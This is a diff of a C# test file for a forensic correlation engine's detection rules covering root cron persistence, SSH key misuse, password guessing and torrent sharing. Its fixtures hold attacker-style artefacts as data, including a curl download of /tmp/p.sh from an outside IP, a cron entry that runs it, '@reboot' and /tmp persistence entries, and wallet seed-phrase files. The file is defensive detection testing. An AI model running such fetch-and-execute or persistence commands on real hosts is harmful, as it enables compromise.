@@ -183,7 +183,7 @@ public sealed class CorrelationP5W2Tests
         Assert.Contains("*/30", f.Fields["title"]);
         Assert.Equal("User", Steps(f)[1].GetProperty("join_key").GetString());
         One(new[] { Lx("Persistence (cron)", ("source_kind", "user_crontab"), ("owner", "root"), ("has_embedded_user_field", "False"), ("entry", "@reboot /dev/shm/x"), ("source_file", "/var/spool/cron/crontabs/root")), Sudo(5) }, "COR-ROOTCRON-01");
-        One(new[] { Lx("Persistence (systemd units)", ("scope", "system"), ("unit_name", "u.service"), ("exec_start", "/home/raj/bin/x"), ("source_file", "/etc/systemd/system/u.service")), Sudo(5) }, "COR-ROOTCRON-01");
+        One(new[] { Lx("Persistence (systemd units)", ("scope", "system"), ("unit_name", "u.service"), ("exec_start", "/tmp/x"), ("source_file", "/etc/systemd/system/u.service")), Sudo(5) }, "COR-ROOTCRON-01");
         var su = Lx("Auth / Logons (journald)", ("event_type", "session_opened"), ("user", "root"), ("process", "su"), ("timestamp_utc", L(5)), ("raw_line", "pam_unix(su-l:session): session opened for user root(uid=0) by raj(uid=1000)"));
         One(new[] { CronD("*/30 * * * * root /tmp/.p5-sync/updater 1"), su }, "COR-ROOTCRON-01");
     }
@@ -302,6 +302,13 @@ public sealed class CorrelationP5W2Tests
         Assert.DoesNotContain(mac, f => f.Fields["auth_method"] == "password" && f.Fields.ContainsKey("fingerprint_sha256"));
     }
 
+    [Fact]
+    public void Sshkey_a_key_that_signed_in_before_the_file_changed_was_there_first_and_is_no_finding()
+    {
+        None(new[] { AuthKey(FpA, min: -5), SshIn(-60, fp: FpA), SshIn(10, fp: FpA) }, "COR-SSHKEY-01");
+        One(new[] { AuthKey(FpA, min: -5), SshIn(-60, fp: FpB), SshIn(10, fp: FpA) }, "COR-SSHKEY-01");   // an earlier sign-in with another key does not count
+    }
+
     // ---- COR-PWGUESS-01 (Linux arm) ---------------------------------------------------------------------------
 
     [Fact]
@@ -319,24 +326,44 @@ public sealed class CorrelationP5W2Tests
         None(Enumerable.Range(0, 6).Select(i => SshFail(i * 20)).Append(SshIn(5, from: "203.0.113.9:1")), "COR-PWGUESS-01");
     }
 
+    [Fact]
+    public void Pwguess_a_burst_and_a_success_from_this_host_still_fire()
+    {
+        var facts = Enumerable.Range(0, 12).Select(i => SshFail(i * 5, user: "p5guess", from: $"127.0.0.1:{48560 + i}")).Append(SshIn(2, user: "p5guess", from: "127.0.0.1:35408")).ToList();
+        One(facts, "COR-PWGUESS-01");
+        None(Enumerable.Range(0, 12).Select(i => SshFail(i * 5, user: "p5guess", from: "127.0.0.1:1")).Append(SshIn(2, user: "p5guess", from: "203.0.113.9:1")), "COR-PWGUESS-01");   // a different source
+        None(Enumerable.Range(0, 12).Select(i => SshFail(i * 5, user: "p5guess", from: "127.0.0.1:1")).Append(SshIn(2, user: "other", from: "127.0.0.1:2")), "COR-PWGUESS-01");   // a different user
+    }
+
+    [Fact]
+    public void P2pshare_only_the_torrents_own_file_or_folder_links_not_other_files_beside_it()
+    {
+        Fact Named(string name) => Mod("crossplatform.filecategory", "P2P Apps", ("record_type", "torrent activity"), ("save_path", "/home/raj/dl"), ("torrent_name", name), ("bytes_uploaded", "100"));
+        One(new[] { Named("pack"), Flag("/home/raj/dl/pack/a.rar") }, "COR-P2PSHARE-01");
+        One(new[] { Named("case.rar"), Flag("/home/raj/dl/case.rar") }, "COR-P2PSHARE-01");
+        None(new[] { Named("pack"), Flag("/home/raj/dl/other.rar") }, "COR-P2PSHARE-01");
+        None(new[] { Named("pack"), Flag("/home/raj/dl/pack2/a.rar") }, "COR-P2PSHARE-01");
+        None(new[] { Named(".."), Flag("/home/raj/a.rar") }, "COR-P2PSHARE-01");
+    }
+
     // ---- COR-P2PSHARE-01 / COR-CLOUDHIT-01 / COR-ARCHIVESTAGE-01 ------------------------------------------------
 
     [Fact]
     public void P2pshare_a_flagged_file_inside_a_torrent_save_folder_takes_the_severity_of_the_hit()
     {
-        var f = One(new[] { Torrent("/home/raj/Downloads/torrents"), Flag("/home/raj/Downloads/torrents/case.rar") }, "COR-P2PSHARE-01");
+        var f = One(new[] { Torrent("/home/raj/Downloads/torrents"), Flag("/home/raj/Downloads/torrents/x.iso") }, "COR-P2PSHARE-01");
         Assert.Equal(Severity.High, f.Severity);
         Assert.Equal(new[] { "record" }, Links(f));
         Assert.Equal("Folder", Steps(f)[1].GetProperty("join_key").GetString());
-        Assert.Equal("/home/raj/downloads/torrents", Steps(f)[1].GetProperty("join_value").GetString());
-        Assert.Equal(Severity.Medium, One(new[] { Torrent("/home/raj/Downloads/torrents"), Flag("/home/raj/Downloads/torrents/case.rar", Severity.Medium) }, "COR-P2PSHARE-01").Severity);
+        Assert.Equal("/home/raj/downloads/torrents/x.iso", Steps(f)[1].GetProperty("join_value").GetString());
+        Assert.Equal(Severity.Medium, One(new[] { Torrent("/home/raj/Downloads/torrents"), Flag("/home/raj/Downloads/torrents/x.iso", Severity.Medium) }, "COR-P2PSHARE-01").Severity);
     }
 
     [Fact]
     public void P2pshare_a_folder_the_client_never_uploaded_from_is_no_finding()
     {
-        None(new[] { Torrent("/home/raj/Downloads/torrents", up: "0"), Flag("/home/raj/Downloads/torrents/case.rar") }, "COR-P2PSHARE-01");
-        None(new[] { Mod("crossplatform.filecategory", "P2P Apps", ("record_type", "torrent activity"), ("save_path", "/home/raj/Downloads/torrents")), Flag("/home/raj/Downloads/torrents/case.rar") }, "COR-P2PSHARE-01");   // no upload count recorded
+        None(new[] { Torrent("/home/raj/Downloads/torrents", up: "0"), Flag("/home/raj/Downloads/torrents/x.iso") }, "COR-P2PSHARE-01");
+        None(new[] { Mod("crossplatform.filecategory", "P2P Apps", ("record_type", "torrent activity"), ("save_path", "/home/raj/Downloads/torrents")), Flag("/home/raj/Downloads/torrents/x.iso") }, "COR-P2PSHARE-01");   // no upload count recorded
     }
 
     [Fact]
@@ -673,7 +700,7 @@ public sealed class CorrelationP5W2Tests
     private static List<Fact> Everything() => new List<Fact>
     {
         Xdg("/tmp/.systemd-helper 86400"), Sudo(5), Hist("curl -o /tmp/p.sh http://203.0.113.9/p.sh"), Hist("chmod +x /tmp/p.sh"), Cron("*/5 * * * * /tmp/p.sh"),
-        AuthKey(FpA), SshIn(10, fp: FpA), Torrent("/home/raj/Downloads/torrents"), Flag("/home/raj/Downloads/torrents/case.rar"),
+        AuthKey(FpA), SshIn(10, fp: FpA), Torrent("/home/raj/Downloads/torrents"), Flag("/home/raj/Downloads/torrents/x.iso"),
         CloudRoot("/home/raj/Dropbox"), Fp("Archive Contents", "/home/raj/Dropbox/pack.zip"), Flag("/home/raj/Dropbox/a.txt"), Missing("Default"), Recovered("Default"),
         Hist("xattr -dr com.apple.quarantine /Users/raj/Downloads/Foo.app", min: 0), Quarantine("Foo.dmg"), AppUse("Foo"),
         Fp("Crypto Wallet Files", "/home/raj/.config/Exodus/exodus.wallet", ("app", "Exodus")), Fp("Wallet Contents", "/home/raj/.config/Exodus/exodus.wallet", ("app", "Exodus"), ("has_seed_phrase", "True")),
@@ -705,7 +732,7 @@ public sealed class CorrelationP5W2Tests
     [Fact]
     public void A_noise_stamped_anchor_never_starts_a_w2_playbook()
     {
-        var flag = Stamp(Flag("/home/raj/Downloads/torrents/case.rar"));
+        var flag = Stamp(Flag("/home/raj/Downloads/torrents/x.iso"));
         None(new[] { Torrent("/home/raj/Downloads/torrents"), flag }, "COR-P2PSHARE-01");
         None(new[] { Stamp(Xdg("/tmp/.h")), Sudo(5) }, "COR-ROOTCRON-01");
     }
